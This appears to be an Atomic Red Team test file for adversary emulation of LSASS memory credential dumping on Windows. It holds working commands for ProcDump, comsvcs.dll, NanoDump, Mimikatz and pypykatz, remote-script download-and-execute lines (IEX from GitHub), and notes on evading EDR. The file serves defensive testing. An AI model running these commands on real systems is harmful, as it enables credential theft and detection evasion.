@@ -1,0 +1,291 @@
+technique_id: T1003.001
+name: 'OS Credential Dumping: LSASS Memory'
+platform: windows
+tests:
+- name: Dump LSASS.exe Memory using ProcDump
+  description: 'The memory of lsass.exe is often dumped for offline credential theft
+    attacks. This can be achieved with Sysinternals
+
+    ProcDump.
+
+
+    Upon successful execution, you should see the following file created c:\windows\temp\lsass_dump.dmp.
+
+
+    If you see a message saying "procdump.exe is not recognized as an internal or
+    external command", try using the  get-prereq_commands to download and install
+    the ProcDump tool first.'
+  command: '"#{procdump_exe}" -accepteula -ma lsass.exe #{output_file}
+
+    '
+  cleanup: 'del "#{output_file}" >nul 2> nul
+
+    '
+  input_arguments:
+    output_file:
+      description: Path where resulting dump should be placed
+      type: path
+      default: C:\Windows\Temp\lsass_dump.dmp
+    procdump_exe:
+      description: Path of Procdump executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\procdump.exe
+- name: Dump LSASS.exe Memory using comsvcs.dll
+  description: 'The memory of lsass.exe is often dumped for offline credential theft
+    attacks. This can be achieved with a built-in dll.
+
+
+    Upon successful execution, you should see the following file created $env:TEMP\lsass-comsvcs.dmp.'
+  command: 'C:\Windows\System32\rundll32.exe C:\windows\System32\comsvcs.dll, MiniDump
+    (Get-Process lsass).id $env:TEMP\lsass-comsvcs.dmp full
+
+    '
+  cleanup: 'Remove-Item $env:TEMP\lsass-comsvcs.dmp -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Dump LSASS.exe Memory using direct system calls and API unhooking
+  description: "The memory of lsass.exe is often dumped for offline credential theft\
+    \ attacks. This can be achieved using direct system calls and API unhooking in\
+    \ an effort to avoid detection. \nhttps://github.com/outflanknl/Dumpert\nhttps://outflank.nl/blog/2019/06/19/red-team-tactics-combining-direct-system-calls-and-srdi-to-bypass-av-edr/\n\
+    Upon successful execution, you should see the following file created C:\\\\windows\\\
+    \\temp\\\\dumpert.dmp.\n\nIf you see a message saying \\\"The system cannot find\
+    \ the path specified.\\\", try using the  get-prereq_commands to download the\
+    \  tool first."
+  command: '"#{dumpert_exe}"
+
+    '
+  cleanup: 'del C:\windows\temp\dumpert.dmp >nul 2> nul
+
+    '
+  input_arguments:
+    dumpert_exe:
+      description: Path of Dumpert executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\Outflank-Dumpert.exe
+- name: Dump LSASS.exe Memory using NanoDump
+  description: 'The NanoDump tool uses syscalls and an invalid dump signature to avoid
+    detection.
+
+
+    https://github.com/helpsystems/nanodump
+
+
+    Upon successful execution, you should find the nanondump.dmp file in the temp
+    directory'
+  command: 'PathToAtomicsFolder\..\ExternalPayloads\nanodump.x64.exe -w "%temp%\nanodump.dmp"
+
+    '
+  cleanup: 'del "%temp%\nanodump.dmp" >nul 2> nul
+
+    '
+  input_arguments: {}
+- name: Dump LSASS.exe Memory using Windows Task Manager
+  description: 'The memory of lsass.exe is often dumped for offline credential theft
+    attacks. This can be achieved with the Windows Task
+
+    Manager and administrative permissions.'
+  command: ''
+  cleanup: ''
+  input_arguments: {}
+- name: Offline Credential Theft With Mimikatz
+  description: 'The memory of lsass.exe is often dumped for offline credential theft
+    attacks. Adversaries commonly perform this offline analysis with
+
+    Mimikatz. This tool is available at https://github.com/gentilkiwi/mimikatz and
+    can be obtained using the get-prereq_commands.'
+  command: '#{mimikatz_exe} "sekurlsa::minidump #{input_file}" "sekurlsa::logonpasswords
+    full" exit
+
+    '
+  cleanup: ''
+  input_arguments:
+    input_file:
+      description: Path of the Lsass dump
+      type: path
+      default: '%tmp%\lsass.DMP'
+    mimikatz_exe:
+      description: Path of the Mimikatz binary
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\x64\mimikatz.exe
+- name: LSASS read with pypykatz
+  description: 'Parses secrets hidden in the LSASS process with python. Similar to
+    mimikatz''s sekurlsa::
+
+
+    Python 3 must be installed, use the get_prereq_command''s to meet the prerequisites
+    for this test.
+
+
+    Successful execution of this test will display multiple usernames and passwords/hashes
+    to the screen.
+
+
+    Will create a Python virtual environment within the External Payloads folder that
+    can be deleted manually post test execution.'
+  command: "\"#{venv_path}\\Scripts\\pypykatz\" live lsa \n"
+  cleanup: 'del "%temp%\nanodump.dmp" > nul 2> nul
+
+    '
+  input_arguments:
+    venv_path:
+      description: Path to the folder for the tactics venv
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\venv_t1003_001
+- name: Dump LSASS.exe Memory using Out-Minidump.ps1
+  description: 'The memory of lsass.exe is often dumped for offline credential theft
+    attacks. This test leverages a pure
+
+    powershell implementation that leverages the MiniDumpWriteDump Win32 API call.
+
+    Upon successful execution, you should see the following file created $env:TEMP\lsass_*.dmp.
+
+
+    Author of Out-Minidump: Matthew Graeber (@mattifestation)'
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    New-Item -Type Directory "PathToAtomicsFolder\..\ExternalPayloads\" -ErrorAction
+    Ignore -Force | Out-Null
+
+    try{ IEX (IWR ''https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1003.001/src/Out-Minidump.ps1'')
+    -ErrorAction Stop}
+
+    catch{ $_; exit $_.Exception.Response.StatusCode.Value__}
+
+    get-process lsass | Out-Minidump
+
+    '
+  cleanup: 'Remove-Item $env:TEMP\lsass_*.dmp -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Create Mini Dump of LSASS.exe using ProcDump
+  description: 'The memory of lsass.exe is often dumped for offline credential theft
+    attacks. This can be achieved with Sysinternals
+
+    ProcDump. This particular method uses -mm to produce a mini dump of lsass.exe
+
+
+    Upon successful execution, you should see the following file created c:\windows\temp\lsass_dump.dmp.
+
+
+    If you see a message saying "procdump.exe is not recognized as an internal or
+    external command", try using the  get-prereq_commands to download and install
+    the ProcDump tool first.'
+  command: '"#{procdump_exe}" -accepteula -mm lsass.exe #{output_file}
+
+    '
+  cleanup: 'del "#{output_file}" >nul 2> nul
+
+    '
+  input_arguments:
+    output_file:
+      description: Path where resulting dump should be placed
+      type: path
+      default: C:\Windows\Temp\lsass_dump.dmp
+    procdump_exe:
+      description: Path of Procdump executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\procdump.exe
+- name: Powershell Mimikatz
+  description: "Dumps credentials from memory via Powershell by invoking a remote\
+    \ mimikatz script.\nIf Mimikatz runs successfully you will see several usernames\
+    \ and hashes output to the screen.\nCommon failures include seeing an \\\"access\
+    \ denied\\\" error which results when Anti-Virus blocks execution. \nOr, if you\
+    \ try to run the test without the required administrative privileges you will\
+    \ see this error near the bottom of the output to the screen \"ERROR kuhl_m_sekurlsa_acquireLSA\""
+  command: 'IEX (New-Object Net.WebClient).DownloadString(''#{remote_script}''); Invoke-Mimikatz
+    -DumpCreds
+
+    '
+  cleanup: ''
+  input_arguments:
+    remote_script:
+      description: URL to a remote Mimikatz script that dumps credentials
+      type: url
+      default: https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f650520c4b1004daf8b3ec08007a0b945b91253a/Exfiltration/Invoke-Mimikatz.ps1
+- name: Dump LSASS with createdump.exe from .Net v5
+  description: 'Use createdump executable from .NET to create an LSASS dump.
+
+
+    [Reference](https://twitter.com/bopin2020/status/1366400799199272960?s=20)'
+  command: '$exePath =  resolve-path "$env:ProgramFiles\dotnet\shared\Microsoft.NETCore.App\5*\createdump.exe"
+
+    & "$exePath" -u -f $env:Temp\dotnet-lsass.dmp (Get-Process lsass).id
+
+    '
+  cleanup: 'Remove-Item $env:Temp\dotnet-lsass.dmp -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Dump LSASS.exe using imported Microsoft DLLs
+  description: "The memory of lsass.exe is often dumped for offline credential theft\
+    \ attacks. This can be achieved by\nimporting built-in DLLs and calling exported\
+    \ functions. Xordump will re-read the resulting minidump \nfile and delete it\
+    \ immediately to avoid brittle EDR detections that signature lsass minidump files.\n\
+    \nUpon successful execution, you should see the following file created $env:TEMP\\\
+    lsass-xordump.t1003.001.dmp."
+  command: '#{xordump_exe} -out #{output_file} -x 0x41
+
+    '
+  cleanup: 'Remove-Item #{output_file} -ErrorAction Ignore
+
+    '
+  input_arguments:
+    xordump_exe:
+      description: Path to xordump
+      type: path
+      default: C:\Windows\Temp\xordump.exe
+    output_file:
+      description: Path where resulting dump should be placed
+      type: path
+      default: C:\Windows\Temp\lsass-xordump.t1003.001.dmp
+- name: Dump LSASS.exe using lolbin rdrleakdiag.exe
+  description: "The memory of lsass.exe is often dumped for offline credential theft\
+    \ attacks. \nThis can be achieved with lolbin rdrleakdiag.exe. \n\nUpon successful\
+    \ execution, you should see the following files created, $env:TEMP\\minidump_<PID>.dmp\
+    \ and  $env:TEMP\\results_<PID>.hlk."
+  command: "if (Test-Path -Path \"$env:SystemRoot\\System32\\rdrleakdiag.exe\") {\n\
+    \      $binary_path = \"$env:SystemRoot\\System32\\rdrleakdiag.exe\"\n  } elseif\
+    \ (Test-Path -Path \"$env:SystemRoot\\SysWOW64\\rdrleakdiag.exe\") {\n      $binary_path\
+    \ = \"$env:SystemRoot\\SysWOW64\\rdrleakdiag.exe\"\n  } else {\n      $binary_path\
+    \ = \"File not found\"\n      exit 1\n  }\n$lsass_pid = get-process lsass |select\
+    \ -expand id\nif (-not (Test-Path -Path\"$env:TEMP\\t1003.001-13-rdrleakdiag\"\
+    )) {New-Item -ItemType Directory -Path $env:TEMP\\t1003.001-13-rdrleakdiag -Force}\
+    \ \nwrite-host $binary_path /p $lsass_pid /o $env:TEMP\\t1003.001-13-rdrleakdiag\
+    \ /fullmemdmp /wait 1\n& $binary_path /p $lsass_pid /o $env:TEMP\\t1003.001-13-rdrleakdiag\
+    \ /fullmemdmp /wait 1\nWrite-Host \"Minidump file, minidump_$lsass_pid.dmp can\
+    \ be found inside $env:TEMP\\t1003.001-13-rdrleakdiag directory.\"\n"
+  cleanup: 'Remove-Item $env:TEMP\t1003.001-13-rdrleakdiag -Recurse -Force -ErrorAction
+    Ignore
+
+    '
+  input_arguments: {}
+- name: Dump LSASS.exe Memory through Silent Process Exit
+  description: "WerFault.exe (Windows Error Reporting process that handles process\
+    \ crashes) can be abused to create a \nmemory dump of lsass.exe, in a directory\
+    \ of your choice. This method relies on a mechanism \nintroduced in Windows 7\
+    \ called Silent Process Exit, which provides the ability to trigger\nspecific\
+    \ actions for a monitored process in one of two scenarios; either the process\
+    \ terminates\nitself by calling ExitProcess(), or another process terminates it\
+    \ via the TerminateProcess() API. \nThe major advantage of this technique is that\
+    \ it does not cause lsass.exe to crash, and since \nWerFault.exe is used to create\
+    \ file dumps all the time (not just lsass.exe), this method provides \nthe added\
+    \ advantage of going undetected. WerFault.exe is a process known for dumping every\
+    \ crashing process, \nfrom an attacker standpoint this is appealing as their illicit\
+    \ credential extraction will \nappear benign because from a defender’s viewpoint\
+    \ it’s within the realm of normal activity.\n\nUpon successful execution, you\
+    \ should find the dump file in directory of your choice or \"%temp%\\SilentProcessExit\"\
+    \ by default."
+  command: 'PathToAtomicsFolder\..\ExternalPayloads\nanodump.x64.exe --silent-process-exit
+    "#{output_folder}"
+
+    '
+  cleanup: 'rmdir "#{output_folder}" /s /q >nul 2> nul
+
+    '
+  input_arguments:
+    output_folder:
+      description: Folder Path where resulting dump should be placed
+      type: path
+      default: '%temp%\SilentProcessExit'
